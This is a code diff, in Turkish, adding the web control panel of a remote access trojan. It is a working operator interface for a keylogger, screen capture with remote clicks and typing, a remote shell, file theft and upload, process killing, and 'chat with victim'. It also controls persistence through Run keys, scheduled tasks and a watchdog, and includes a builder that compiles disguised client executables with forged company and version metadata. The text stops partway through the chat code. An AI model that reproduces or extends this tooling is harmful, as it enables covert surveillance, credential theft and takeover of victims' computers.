+              <div class="fld"><label>Dosya Sürümü</label><input type="text" id="b-fver" placeholder="1.0.0.0"></div>
+              <div class="fld"><label>Ürün Sürümü</label><input type="text" id="b-pver" placeholder="1.0.0.0"></div>
+              <div class="fld wide">
+                <label>Çıktı Dosya Adı</label>
+                <input type="text" id="b-out" placeholder="client">
+                <span class="desc">build/client.exe olarak üretilir</span>
+              </div>
+              <div class="fld wide">
+                <label>İkon (.ico)</label>
+                <div style="display:flex;gap:8px;align-items:center">
+                  <input type="file" id="b-icon" accept=".ico" style="font-size:12px">
+                  <span class="desc" id="b-iconname">seçilmedi — varsayılan ikon</span>
+                </div>
+              </div>
+            </div>
+            <div style="margin-top:16px;display:flex;gap:10px">
+              <button class="btn" id="b-go">Build Al</button>
+              <span class="status" id="b-status" style="align-self:center"></span>
+            </div>
+          </div>
+        </div>
+
+        <div style="display:flex;flex-direction:column;gap:24px">
+          <div class="panel" style="margin-bottom:0">
+            <div class="panel-h"><h3>Build Log</h3></div>
+            <div class="buildlog" id="b-log">build bekleniyor...</div>
+          </div>
+          <div class="panel" style="margin-bottom:0">
+            <div class="panel-h"><h3>Üretilen Dosyalar</h3></div>
+            <div class="panel-b flush">
+              <table>
+                <thead><tr><th>Dosya</th><th>Boyut</th><th></th></tr></thead>
+                <tbody id="b-list"><tr><td colspan="3" class="muted">yok</td></tr></tbody>
+              </table>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-settings">
+      <div class="grid2">
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Panel Tercihleri</h3></div>
+          <div class="panel-b">
+            <div class="formcol">
+              <div class="fld">
+                <label>Otomatik yenileme (sn)</label>
+                <input type="number" id="set-refresh" min="1" max="60">
+                <span class="desc">İstemciler sayfası yenileme aralığı</span>
+              </div>
+              <div class="fld">
+                <label>Varsayılan shell timeout (sn)</label>
+                <input type="text" id="set-timeout" value="35" readonly class="muted">
+                <span class="desc">sunucu tarafı, sözleşme ile sabit</span>
+              </div>
+              <div><button class="btn" id="set-save">Kaydet</button></div>
+            </div>
+          </div>
+        </div>
+
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Persistence Kontrolü</h3><span class="hint" id="ps-hint">hedef gerekli</span></div>
+          <div class="panel-b">
+            <div class="formcol">
+              <div class="buildlog" id="ps-log" style="max-height:160px">durum alınmadı.</div>
+              <div style="display:flex;gap:8px;flex-wrap:wrap">
+                <button class="btn" id="ps-status">Durum</button>
+                <button class="btn" id="ps-on">Aç</button>
+                <button class="btn" id="ps-off">Kapat</button>
+                <span style="flex:1"></span>
+                <button class="btn danger" id="ps-uninstall">Kaldır + Çıkış</button>
+              </div>
+              <div class="note"><b>Kaldır</b>: Run key + görev + watchdog silinir, istemci kendini imha eder ve çıkar.</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="page" id="pg-conn">
+      <div class="grid2">
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Dinleyiciler</h3></div>
+          <div class="panel-b">
+            <div class="formcol">
+              <div class="fld">
+                <label>Panel Bind (localhost)</label>
+                <input type="text" id="cn-bind">
+                <span class="desc">panelin bağlanacağı arayüz — varsayılan 127.0.0.1</span>
+              </div>
+              <div class="fld">
+                <label>Panel Portu</label>
+                <input type="number" id="cn-pport">
+                <span class="desc">server.py bu portu tarayıcıda açar</span>
+              </div>
+              <div class="fld">
+                <label>C2 Portu</label>
+                <input type="number" id="cn-cport">
+                <span class="desc">istemcilerin bağlandığı TCP portu — tüm arayüzlerde dinler</span>
+              </div>
+              <div class="fld">
+                <label>Dış IP (port forwarding)</label>
+                <input type="text" id="cn-ext" placeholder="boş = otomatik algıla">
+                <span class="desc">builder'daki Raw URL için kullanılır</span>
+              </div>
+              <div style="display:flex;gap:10px">
+                <button class="btn" id="cn-save">Kaydet + Yeniden Başlat</button>
+              </div>
+              <div class="note" id="cn-note">panel portu değişirse panel yeni adreste açılır</div>
+            </div>
+          </div>
+        </div>
+
+        <div class="panel" style="margin-bottom:0">
+          <div class="panel-h"><h3>Durum</h3></div>
+          <div class="panel-b">
+            <div class="formcol">
+              <div class="note">
+                panel: <b id="cn-s1">—</b><br>
+                c2: <b id="cn-s2">—</b><br>
+                dış ip: <b id="cn-s3">—</b><br>
+                istemci: <b id="cn-s4">—</b>
+              </div>
+              <div class="note">C2 portu değişecekse yönlendirme (port forwarding) kuralını da güncelle.</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+  </div>
+</main>
+
+<div class="toast" id="toast"></div>
+
+<script>
+"use strict";
+const $ = s => document.querySelector(s);
+const $$ = s => document.querySelectorAll(s);
+
+function toast(msg, isErr) {
+  const t = $("#toast");
+  t.textContent = msg;
+  t.classList.toggle("err", !!isErr);
+  t.classList.add("show");
+  clearTimeout(t._h);
+  t._h = setTimeout(() => t.classList.remove("show"), 3200);
+}
+async function jget(path) {
+  const r = await fetch(path);
+  if (!r.ok) throw new Error(path + " → HTTP " + r.status);
+  return r.json();
+}
+async function jpost(path, body) {
+  const r = await fetch(path, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(body)
+  });
+  if (!r.ok) throw new Error(path + " → HTTP " + r.status);
+  return r.json();
+}
+function b64ToBytes(b64) {
+  const bin = atob(b64);
+  const u = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) u[i] = bin.charCodeAt(i);
+  return u;
+}
+function b64ToText(b64) { return new TextDecoder().decode(b64ToBytes(b64)); }
+function bytesToB64(u) {
+  let s = "";
+  const CH = 0x8000;
+  for (let i = 0; i < u.length; i += CH)
+    s += String.fromCharCode.apply(null, u.subarray(i, i + CH));
+  return btoa(s);
+}
+function textToB64(t) { return bytesToB64(new TextEncoder().encode(t)); }
+
+let STATE = null;
+let TARGET = "";
+
+async function sendCmd(cmd, args, argsB64) {
+  if (!TARGET) throw new Error("önce hedef seç");
+  const body = { id: TARGET, cmd, args: args || "" };
+  if (argsB64 !== undefined && argsB64 !== null) body.args_b64 = argsB64;
+  const r = await jpost("/api/cmd", body);
+  if (!r.ok) throw new Error(r.err || "komut başarısız");
+  return r.b64 || "";
+}
+
+const PAGES = {
+  clients:  ["İstemciler", "/ bağlı cihazlar"],
+  desktop:  ["Uzak Masaüstü", "/ ekran + giriş"],
+  keylog:   ["Keylogger", "/ tuş yakalama"],
+  chat:     ["Sohbet", "/ kurbanla mesajlaşma"],
+  shell:    ["Shell", "/ uzak komut satırı"],
+  files:    ["Dosya Yöneticisi", "/ uzak dosya sistemi"],
+  procs:    ["Süreçler", "/ çalışan işlemler"],
+  tasks:    ["Otomatik Görevler", "/ zamanlanmış komutlar"],
+  send:     ["Dosya Gönder", "/ hedefe aktarım"],
+  builder:  ["Builder", "/ exe üretimi"],
+  settings: ["Ayarlar", "/ panel + persistence"],
+  conn:     ["Bağlantı Ayarları", "/ port yapılandırması"],
+};
+function go(pg) {
+  $$(".page").forEach(s => s.classList.remove("active"));
+  $("#pg-" + pg).classList.add("active");
+  $$("#menu a").forEach(a => a.classList.toggle("active", a.dataset.pg === pg));
+  $("#ptitle").textContent = PAGES[pg][0];
+  $("#psub").textContent = PAGES[pg][1];
+  if (pg === "builder") loadBuilder();
+  if (pg === "conn") fillConn();
+  if (pg === "settings") fillSettings();
+  if (pg === "chat") loadChat();
+  if (pg === "tasks") loadTasks();
+}
+$$("#menu a").forEach(a => a.addEventListener("click", () => go(a.dataset.pg)));
+
+function flagImg(code) {
+  if (!code) return "";
+  return `<img class="flag" src="flags/${code.toLowerCase()}.png" alt="" onerror="this.style.display='none'">`;
+}
+function ago(ts) {
+  if (!ts) return "—";
+  const d = Math.floor(Date.now() / 1000) - ts;
+  if (d < 10) return "az önce";
+  if (d < 60) return d + " sn önce";
+  if (d < 3600) return Math.floor(d / 60) + " dk önce";
+  if (d < 86400) return Math.floor(d / 3600) + " sa önce";
+  return Math.floor(d / 86400) + " gün önce";
+}
+function renderState() {
+  const s = STATE;
+  $("#s-online").textContent = s.stats.online;
+  $("#s-total").textContent = s.stats.total;
+  $("#s-offline").textContent = s.stats.offline;
+  $("#s-pending").textContent = s.stats.pending;
+  $("#cnt-online").textContent = s.stats.online;
+  $("#c2status").innerHTML = `C2 <b class="${s.stats.online >= 0 ? "" : "off"}">:${s.c2_port}</b> · panel :${s.panel_port}`;
+
+  const sel = $("#target");
+  const keep = TARGET;
+  const online = s.clients.filter(c => c.online);
+  sel.innerHTML = `<option value="">— seçilmedi —</option>` +
+    online.map(c => `<option value="${c.id}">${c.host} (${c.ip})</option>`).join("");
+  sel.value = online.some(c => c.id === keep) ? keep : "";
+  TARGET = sel.value;
+
+  const q = ($("#csearch").value || "").toLowerCase();
+  const list = s.clients.filter(c =>
+    !q || c.ip.toLowerCase().includes(q) || c.host.toLowerCase().includes(q) ||
+    c.user.toLowerCase().includes(q) || (c.country_name || "").toLowerCase().includes(q));
+  $("#rows").innerHTML = list.length ? list.map(c => `
+    <tr data-id="${c.id}" class="${c.id === TARGET ? "sel" : ""}">
+      <td><span class="st ${c.online ? "on" : "off"}">${c.online ? "ONLINE" : "OFFLINE"}</span></td>
+      <td class="mono">${c.ip}</td>
+      <td>${flagImg(c.country)}${c.user}</td>
+      <td class="muted">${c.country ? flagImg(c.country) + c.country_name : "—"}</td>
+      <td>${c.os}</td>
+      <td class="mono muted">${c.host}</td>
+      <td class="muted">${ago(c.last_seen)}</td>
+      <td>
+        <div class="rowacts">
+          <button data-a="shell" data-id="${c.id}">Shell</button>
+          <button data-a="desktop" data-id="${c.id}">Masaüstü</button>
+          <button data-a="uninstall" data-id="${c.id}" class="danger">Kaldır</button>
+        </div>
+      </td>
+    </tr>`).join("") :
+    `<tr><td colspan="8" class="muted">kayıt yok — istemci bağlanınca görünür</td></tr>`;
+
+  $("#feed").innerHTML = s.events.map(e =>
+    `<div class="item"><span class="t">${e.t}</span><span>${e.m}</span></div>`).join("") ||
+    `<div class="item"><span class="t">—</span><span class="muted">olay yok</span></div>`;
+
+  const byC = {};
+  online.forEach(c => {
+    const k = c.country || "?";
+    byC[k] = byC[k] || { n: 0, name: c.country_name || "Bilinmiyor" };
+    byC[k].n++;
+  });
+  const tot = online.length || 1;
+  const entries = Object.entries(byC).sort((a, b) => b[1].n - a[1].n);
+  $("#bars").innerHTML = entries.length ? entries.map(([code, v]) => {
+    const pct = Math.round(v.n / tot * 100);
+    return `<div class="bar-row">
+      <div class="top"><span>${flagImg(code)}${v.name}</span><span class="pct">%${pct}</span></div>
+      <div class="track"><div class="fill" style="width:${pct}%"></div></div>
+    </div>`;
+  }).join("") : `<div class="muted" style="font-size:12px">bağlı istemci yok</div>`;
+
+  $$("#rows tr[data-id]").forEach(tr => {
+    tr.addEventListener("click", e => {
+      if (e.target.tagName === "BUTTON") return;
+      TARGET = tr.dataset.id;
+      $("#target").value = TARGET;
+      renderState();
+      syncTargetHints();
+    });
+  });
+  $$("#rows button[data-a]").forEach(b => {
+    b.addEventListener("click", async e => {
+      e.stopPropagation();
+      if (b.dataset.a === "uninstall") {
+        if (!confirm("Bu istemciden kaldır + çıkış? persistence silinir ve istemci kapanır.")) return;
+        try { await sendCmd("uninstall"); toast("kaldırma komutu gönderildi"); refresh(); } catch (err) { toast(err.message, true); }
+        return;
+      }
+      TARGET = b.dataset.id;
+      $("#target").value = TARGET;
+      syncTargetHints();
+      go(b.dataset.a === "shell" ? "shell" : "desktop");
+    });
+  });
+  syncTargetHints();
+}
+function syncTargetHints() {
+  const t = TARGET;
+  const c = (STATE && STATE.clients || []).find(x => x.id === t);
+  const name = c ? c.host : "hedef seçilmedi";
+  $("#sh-hint").textContent = name;
+  $("#kl-hint").textContent = name;
+  $("#fm-hint").textContent = name;
+  $("#pr-hint").textContent = name;
+  $("#sd-hint").textContent = name;
+  $("#ps-hint").textContent = name;
+  $("#rd-target").textContent = name;
+  $("#chat-hint").textContent = name;
+  $("#tasks-hint").textContent = name;
+}
+$("#target").addEventListener("change", e => {
+  TARGET = e.target.value;
+  syncTargetHints();
+  renderState();
+});
+$("#csearch").addEventListener("input", () => STATE && renderState());
+
+async function refresh() {
+  try {
+    STATE = await jget("/api/state");
+    renderState();
+  } catch (e) {
+    $("#c2status").innerHTML = `C2 <b class="off">bağlantı yok</b>`;
+  }
+}
+
+const term = $("#term");
+function termLine(cls, html) {
+  const d = document.createElement("div");
+  d.className = cls;
+  d.innerHTML = html;
+  term.appendChild(d);
+  term.scrollTop = term.scrollHeight;
+}
+async function runShell() {
+  const cmd = $("#sh-in").value;
+  if (!cmd.trim()) return;
+  if (cmd.trim() === "exit") { term.innerHTML = ""; return; }
+  $("#sh-in").value = "";
+  termLine("p", `&gt; <b>${cmd.replace(/</g, "&lt;")}</b>`);
+  termLine("", "çalıştırılıyor...");
+  try {
+    const out = b64ToText(await sendCmd("shell", cmd));
+    term.lastChild.remove();
+    termLine("", out.replace(/</g, "&lt;").replace(/\n/g, "<br>") || "<span class='muted'>(boş çıktı)</span>");
+  } catch (e) {
+    term.lastChild.remove();
+    termLine("e", "hata: " + e.message);
+  }
+}
+$("#sh-go").addEventListener("click", runShell);
+$("#sh-in").addEventListener("keydown", e => { if (e.key === "Enter") runShell(); });
+
+let klTimer = null;
+async function klFetch() {
+  try {
+    const out = b64ToText(await sendCmd("keylog", "fetch"));
+    const box = $("#klog");
+    if (out) {
+      if (box.textContent.startsWith("henüz veri")) box.textContent = "";
+      box.textContent += out;
+      box.scrollTop = box.scrollHeight;
+    }
+  } catch (e) { toast("keylog: " + e.message, true); }
+}
+$("#kl-start").addEventListener("click", async () => {
+  try { await sendCmd("keylog", "start"); toast("keylog başlatıldı"); }
+  catch (e) { toast(e.message, true); }
+});
+$("#kl-stop").addEventListener("click", async () => {
+  try { await sendCmd("keylog", "stop"); toast("keylog durduruldu"); }
+  catch (e) { toast(e.message, true); }
+});
+$("#kl-fetch").addEventListener("click", klFetch);
+$("#kl-clear").addEventListener("click", () => $("#klog").textContent = "temizlendi.");
+$("#kl-auto").addEventListener("change", e => {
+  clearInterval(klTimer);
+  if (e.target.checked) klTimer = setInterval(klFetch, 3000);
+});
+
+const canvas = $("#screen");
+const ctx = canvas.getContext("2d");
+let shotTimer = null;
+async function takeShot() {
+  if (!TARGET) { toast("hedef seç", true); return; }
+  $("#btn-shot").disabled = true;
+  try {
+    const b64 = await sendCmd("screenshot");
+    const bytes = b64ToBytes(b64);
+    let nl = bytes.indexOf(10);
+    if (nl < 0) throw new Error("geçersiz görüntü");
+    const dims = new TextDecoder().decode(bytes.slice(0, nl)).split("x");
+    const W = +dims[0], H = +dims[1];
+    const px = bytes.subarray(nl + 1);
+    if (px.length < W * H * 3) throw new Error("eksik görüntü verisi");
+    canvas.width = W; canvas.height = H;
+    const img = ctx.createImageData(W, H);
+    const d = img.data;
+    for (let i = 0, j = 0; i < W * H * 3; i += 3, j += 4) {
+      d[j] = px[i + 2]; d[j + 1] = px[i + 1]; d[j + 2] = px[i]; d[j + 3] = 255;
+    }
+    ctx.putImageData(img, 0, 0);
+    canvas.style.display = "block";
+    $("#screenph").style.display = "none";
+    $("#rd-res").textContent = W + " × " + H;
+    $("#shot-info").textContent = "son: " + new Date().toLocaleTimeString();
+  } catch (e) {
+    toast("ekran: " + e.message, true);
+  } finally {
+    $("#btn-shot").disabled = false;
+  }
+}
+$("#btn-shot").addEventListener("click", takeShot);
+$("#shot-int").addEventListener("change", e => {
+  clearInterval(shotTimer);
+  const v = +e.target.value;
+  if (v > 0) shotTimer = setInterval(takeShot, v * 1000);
+});
+canvas.addEventListener("click", async e => {
+  if (!TARGET || !canvas.width) return;
+  const r = canvas.getBoundingClientRect();
+  const x = Math.round((e.clientX - r.left) / r.width * canvas.width);
+  const y = Math.round((e.clientY - r.top) / r.height * canvas.height);
+  try { await sendCmd("click", x + "," + y); }
+  catch (err) { toast("tıklama: " + err.message, true); }
+});
+async function sendType() {
+  const v = $("#rd-type").value;
+  if (!v) return;
+  try { await sendCmd("type", v); $("#rd-type").value = ""; }
+  catch (e) { toast(e.message, true); }
+}
+$("#btn-type").addEventListener("click", sendType);
+$("#rd-type").addEventListener("keydown", e => { if (e.key === "Enter") sendType(); });
+$("#keyrow").addEventListener("click", async e => {
+  const k = e.target.dataset.k;
+  if (!k) return;
+  try { await sendCmd("key", k); }
+  catch (err) { toast(err.message, true); }
+});
+
+let fmPath = "C:\\";
+function fmtSize(n) {
+  if (n < 1024) return n + " B";
+  if (n < 1048576) return (n / 1024).toFixed(1) + " KB";
+  if (n < 1073741824) return (n / 1048576).toFixed(1) + " MB";
+  return (n / 1073741824).toFixed(2) + " GB";
+}
+function renderCrumb() {
+  const parts = fmPath.split("\\").filter(Boolean);
+  let acc = "";
+  let html = `<b data-p="\\">C:\\</b>`;
+  parts.forEach((p, i) => {
+    if (i === 0 && /^[A-Za-z]:$/.test(p)) { acc = p; return; }
+    acc += "\\" + p;
+    html += ` › <b data-p="${acc.replace(/"/g, "&quot;")}">${p}</b>`;
+  });
+  $("#fm-crumb").innerHTML = html;
+  $$("#fm-crumb b").forEach(b => b.addEventListener("click", () => {
+    fmPath = b.dataset.p.endsWith(":") ? b.dataset.p + "\\" : b.dataset.p;
+    fmLoad();
+  }));
+}
+async function fmLoad() {
+  if (!TARGET) { toast("hedef seç", true); return; }
+  $("#fm-path").value = fmPath;
+  renderCrumb();
+  try {
+    const out = b64ToText(await sendCmd("ls", fmPath));
+    const lines = out.split("\n").filter(Boolean);
+    $("#fm-rows").innerHTML = lines.map(l => {
+      const [name, size, type, mtime] = l.split("\t");
+      const esc = name.replace(/</g, "&lt;");
+      if (type === "D") {
+        return `<tr data-d="${name.replace(/"/g, "&quot;")}"><td><b>${esc}</b></td><td class="muted">—</td><td class="muted">klasör</td><td class="muted">${mtime || ""}</td><td></td></tr>`;
+      }
+      return `<tr data-f="${name.replace(/"/g, "&quot;")}"><td>${esc}</td><td class="mono">${fmtSize(+size || 0)}</td><td class="muted">dosya</td><td class="muted">${mtime || ""}</td>
+        <td><div class="rowacts"><button data-dl="${name.replace(/"/g, "&quot;")}">İndir</button></div></td></tr>`;
+    }).join("") || `<tr><td colspan="5" class="muted">boş klasör</td></tr>`;
+
+    $$("#fm-rows tr[data-d]").forEach(tr => tr.addEventListener("click", () => {
+      fmPath = (fmPath.endsWith("\\") ? fmPath : fmPath + "\\") + tr.dataset.d;
+      fmLoad();
+    }));
+    $$("#fm-rows button[data-dl]").forEach(b => b.addEventListener("click", async e => {
+      e.stopPropagation();
+      const full = (fmPath.endsWith("\\") ? fmPath : fmPath + "\\") + b.dataset.dl;
+      try {
+        const b64 = await sendCmd("read", full);
+        const blob = new Blob([b64ToBytes(b64)]);
+        const a = document.createElement("a");
+        a.href = URL.createObjectURL(blob);
+        a.download = b.dataset.dl;
+        a.click();
+        URL.revokeObjectURL(a.href);
+        toast("indirildi: " + b.dataset.dl);
+      } catch (err) { toast("indirme: " + err.message, true); }
+    }));
+  } catch (e) {
+    $("#fm-rows").innerHTML = `<tr><td colspan="5" class="muted">hata: ${e.message}</td></tr>`;
+  }
+}
+$("#fm-go").addEventListener("click", () => { fmPath = $("#fm-path").value || "C:\\"; fmLoad(); });
+$("#fm-path").addEventListener("keydown", e => { if (e.key === "Enter") { fmPath = $("#fm-path").value; fmLoad(); } });
+$("#fm-up").addEventListener("click", () => {
+  const p = fmPath.replace(/\\+$/, "");
+  const i = p.lastIndexOf("\\");
+  fmPath = i > 2 ? p.slice(0, i + 1) : p.slice(0, 2) + "\\";
+  fmLoad();
+});
+$("#fm-upload").addEventListener("click", () => {
+  if (!TARGET) return toast("hedef seç", true);
+  $("#fm-file").click();
+});
+$("#fm-file").addEventListener("change", async e => {
+  const f = e.target.files[0];
+  if (!f) return;
+  const full = (fmPath.endsWith("\\") ? fmPath : fmPath + "\\") + f.name;
+  try {
+    const buf = new Uint8Array(await f.arrayBuffer());
+    const pathBytes = new TextEncoder().encode(full);
+    const raw = new Uint8Array(pathBytes.length + 1 + buf.length);
+    raw.set(pathBytes, 0); raw[pathBytes.length] = 10; raw.set(buf, pathBytes.length + 1);
+    await sendCmd("write", "", bytesToB64(raw));
+    toast("yüklendi: " + f.name);
+    fmLoad();
+  } catch (err) { toast("yükleme: " + err.message, true); }
+  e.target.value = "";
+});
+
+async function prLoad() {
+  if (!TARGET) { toast("hedef seç", true); return; }
+  try {
+    const out = b64ToText(await sendCmd("ps"));
+    const lines = out.split("\n").filter(Boolean);
+    $("#pr-rows").innerHTML = lines.map(l => {
+      const [name, pid, mem, path] = l.split("\t");
+      return `<tr>
+        <td><b>${name.replace(/</g, "&lt;")}</b></td>
+        <td class="mono">${pid}</td>
+        <td class="mono muted">${(+mem || 0).toLocaleString()} KB</td>
+        <td class="mono muted" style="max-width:340px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${(path || "").replace(/</g, "&lt;")}</td>
+        <td><div class="rowacts"><button data-kill="${pid}">Sonlandır</button></div></td>
+      </tr>`;
+    }).join("") || `<tr><td colspan="5" class="muted">yok</td></tr>`;
+    $$("#pr-rows button[data-kill]").forEach(b => b.addEventListener("click", async () => {
+      try { await sendCmd("kill", b.dataset.kill); toast("sonlandırıldı: " + b.dataset.kill); prLoad(); }
+      catch (e) { toast(e.message, true); }
+    }));
+  } catch (e) {
+    $("#pr-rows").innerHTML = `<tr><td colspan="5" class="muted">hata: ${e.message}</td></tr>`;
+  }
+}
+$("#pr-refresh").addEventListener("click", prLoad);
+
+$("#sd-pick").addEventListener("click", () => $("#sd-file").click());
+$("#sd-file").addEventListener("change", e => {
+  const f = e.target.files[0];
+  $("#sd-name").value = f ? f.name : "";
+});
+$("#sd-send").addEventListener("click", async () => {
+  const f = $("#sd-file").files[0];
+  const log = $("#sd-log");
+  if (!TARGET) return toast("hedef seç", true);
+  if (!f) return toast("dosya seç", true);
+  const dir = $("#sd-dir").value || "C:\\Temp";
+  const full = (dir.endsWith("\\") ? dir : dir + "\\") + f.name;
+  log.textContent = "gönderiliyor: " + full + " (" + fmtSize(f.size) + ")...";
+  try {
+    const buf = new Uint8Array(await f.arrayBuffer());
+    const pathBytes = new TextEncoder().encode(full);
+    const raw = new Uint8Array(pathBytes.length + 1 + buf.length);
+    raw.set(pathBytes, 0); raw[pathBytes.length] = 10; raw.set(buf, pathBytes.length + 1);
+    await sendCmd("write", "", bytesToB64(raw));
+    log.textContent = "tamam: " + full + " (" + fmtSize(f.size) + ")";
+    toast("gönderildi");
+  } catch (e) {
+    log.textContent = "hata: " + e.message;
+    toast(e.message, true);
+  }
+});
+
+function fillBuilder(d) {
+  $("#b-ip").value = d.ip || "";
+  $("#b-port").value = d.port || 7777;
+  $("#b-raw").value = d.raw_url || "";
+  $("#b-app").value = d.app_name || "";
+  $("#b-product").value = d.assembly.product || "";
+  $("#b-desc").value = d.assembly.description || "";
+  $("#b-company").value = d.assembly.company || "";
+  $("#b-copy").value = d.assembly.copyright || "";
+  $("#b-fver").value = d.assembly.file_version || "";
+  $("#b-pver").value = d.assembly.product_version || "";
+  $("#b-out").value = d.assembly.output || "client";
+  $("#b-antikill").checked = !!d.options.antikill;
+  $("#b-reg").checked = !!d.options.registry;
+  $("#b-task").checked = !!d.options.schtasks;
+  $("#b-compiler").textContent = d.compiler && d.compiler.ok
+    ? "compiler: hazır (" + (d.compiler.gcc || "").split("\\").pop() + ")"
+    : "compiler: YOK — " + ((d.compiler && d.compiler.err) || "gcc/windres bulunamadı");
+}
+function renderBuilds(builds) {
+  $("#b-list").innerHTML = builds.length ? builds.map(b => `
+    <tr>
+      <td class="mono">${b.name}</td>
+      <td class="mono muted">${fmtSize(b.size)}</td>
+      <td><div class="rowacts"><button data-dl="${b.name}">İndir</button></div></td>
+    </tr>`).join("") : `<tr><td colspan="3" class="muted">yok</td></tr>`;
+  $$("#b-list button[data-dl]").forEach(b => b.addEventListener("click", () => {
+    window.location.href = "/dl/" + encodeURIComponent(b.dataset.dl);
+  }));
+}
+async function loadBuilder() {
+  try {
+    const d = await jget("/api/builder");
+    fillBuilder(d);
+    renderBuilds(d.builds || []);
+  } catch (e) { toast("builder: " + e.message, true); }
+}
+$("#b-parse").addEventListener("click", () => {
+  const raw = $("#b-raw").value.trim();
+  const m = raw.match(/^(?:https?:\/\/)?([^\/:]+):(\d+)/);
+  if (!m) return toast("URL ayrıştırılamadı — biçim: http://ip:port", true);
+  $("#b-ip").value = m[1];
+  $("#b-port").value = m[2];
+  toast("ayarlandı: " + m[1] + ":" + m[2]);
+});
+$("#b-icon").addEventListener("change", e => {
+  $("#b-iconname").textContent = e.target.files[0] ? e.target.files[0].name : "seçilmedi — varsayılan ikon";
+});
+$("#b-go").addEventListener("click", async () => {
+  const log = $("#b-log");
+  const st = $("#b-status");
+  st.textContent = "build sürüyor...";
+  $("#b-go").disabled = true;
+  log.textContent = "hazırlanıyor...";
+  try {
+    const meta = {
+      ip: $("#b-ip").value.trim(),
+      port: parseInt($("#b-port").value, 10) || 0,
+      raw_url: $("#b-raw").value.trim(),
+      app_name: $("#b-app").value.trim(),
+      assembly: {
+        product: $("#b-product").value,
+        description: $("#b-desc").value,
+        company: $("#b-company").value,
+        copyright: $("#b-copy").value,
+        file_version: $("#b-fver").value,
+        product_version: $("#b-pver").value,
+        output: $("#b-out").value.trim() || "client"
+      },
+      options: {
+        antikill: $("#b-antikill").checked,
+        registry: $("#b-reg").checked,
+        schtasks: $("#b-task").checked
+      }
+    };
+    const fd = new FormData();
+    fd.append("meta", JSON.stringify(meta));
+    const icon = $("#b-icon").files[0];
+    if (icon) fd.append("icon", icon);
+    const r = await fetch("/api/build", { method: "POST", body: fd });
+    const j = await r.json();
+    log.innerHTML = (j.log || "").replace(/</g, "&lt;")
+      .replace(/\n/g, "<br>")
+      .replace(/(error:|ERROR|fatal)/gi, '<span class="err">$1</span>')
+      .replace(/(başarılı|OK\b)/gi, '<span class="ok">$1</span>');
+    if (j.ok) {
+      toast("build tamam: " + j.file);
+      st.textContent = "✓ " + j.file;
+      const d = await jget("/api/builder");
+      renderBuilds(d.builds || []);
+    } else {
+      st.textContent = "build başarısız";
+      toast("build başarısız", true);
+    }
+  } catch (e) {
+    log.textContent = "hata: " + e.message;
+    st.textContent = "hata";
+    toast(e.message, true);
+  } finally {
+    $("#b-go").disabled = false;
+  }
+});
+
+async function psCmd(sub) {
+  try {
+    const out = b64ToText(await sendCmd("persist", sub));
+    $("#ps-log").textContent = out || "(boş)";
+  } catch (e) { $("#ps-log").textContent = "hata: " + e.message; }
+}
+$("#ps-status").addEventListener("click", () => psCmd("status"));
+$("#ps-on").addEventListener("click", () => psCmd("enable"));
+$("#ps-off").addEventListener("click", () => psCmd("disable"));
+$("#ps-uninstall").addEventListener("click", async () => {
+  if (!confirm("Hedeften kaldır + çıkış? persistence silinir, istemci kapanır.")) return;
+  try { await sendCmd("uninstall"); toast("kaldırma komutu gönderildi"); }
+  catch (e) { toast(e.message, true); }
+});
+
+function fillSettings() {
+  const r = localStorage.getItem("abri_refresh") || "3";
+  $("#set-refresh").value = r;
+}
+$("#set-save").addEventListener("click", () => {
+  localStorage.setItem("abri_refresh", $("#set-refresh").value || "3");
+  setupPoll();
+  toast("kaydedildi");
+});
+
+async function fillConn() {
+  try {
+    const s = await jget("/api/settings");
+    $("#cn-bind").value = s.bind;
+    $("#cn-pport").value = s.panel_port;
+    $("#cn-cport").value = s.c2_port;
+    $("#cn-ext").value = s.external_ip || "";
+    $("#cn-s1").textContent = s.bind + ":" + s.panel_port;
+    $("#cn-s2").textContent = "0.0.0.0:" + s.c2_port;
+    if (STATE) {
+      $("#cn-s3").textContent = STATE.public_ip || "algılanamadı";
+      $("#cn-s4").textContent = STATE.stats.online + " online / " + STATE.stats.total + " kayıt";
+    }
+  } catch (e) { toast(e.message, true); }
+}
+$("#cn-save").addEventListener("click", async () => {
+  try {
+    const r = await jpost("/api/settings", {
+      bind: $("#cn-bind").value.trim() || "127.0.0.1",
+      panel_port: parseInt($("#cn-pport").value, 10) || 8080,
+      c2_port: parseInt($("#cn-cport").value, 10) || 7777,
+      external_ip: $("#cn-ext").value.trim()
+    });
+    toast(r.msg || "kaydedildi");
+    $("#cn-note").innerHTML = r.msg ? "<b>" + r.msg + "</b>" : "kaydedildi";
+    refresh();
+  } catch (e) { toast(e.message, true); }
+});
+
+let pollTimer = null;
+function setupPoll() {
+  clearInterval(pollTimer);
+  const v = Math.max(1, parseInt(localStorage.getItem("abri_refresh"), 10) || 3);
+  pollTimer = setInterval(refresh, v * 1000);
+}
+setupPoll();
+refresh();
+
+let chatTimer = null;
+function chatMsg(html, cls) {
+  const d = document.createElement("div");
+  d.className = "msg " + (cls || "victim");
+  d.innerHTML = html;
+  $("#chat-msg").appendChild(d);
+  $("#chat-msg").scrollTop = $("#chat-msg").scrollHeight;
+}
+async function chatFetch() {
+  if (!TARGET) return;
+  try {
+    const out = b64ToText(await sendCmd("chat", "fetch"));
+    const lines = out.split("\n").filter(Boolean);
+    for (const l of lines) {
+      const p = l.split("\t");
+      if (p[0] === "M" && p[1] && p[2]) {
+        const ts = new Date(Number(p[1]) * 1000).toLocaleTimeString();
+        const txt = b64ToText(p[2]).replace(/</g, "&lt;");
+        chatMsg(`<span class="ts">${ts}</span><b>OPERATÖR:</b> ${txt}`, "op");
+      } else if (p[0] === "F" && p[1] && p[2] && p[3]) {
+        const ts = new Date(Number(p[1]) * 1000).toLocaleTimeString();
+        const name = p[2].replace(/</g, "&lt;");
+        const blob = new Blob([b64ToBytes(p[3])]);
+        const url = URL.createObjectURL(blob);
+        const item = document.createElement("div");
+        item.className = "file-item";
+        const b64len = Math.floor(p[3].length * 3 / 4);
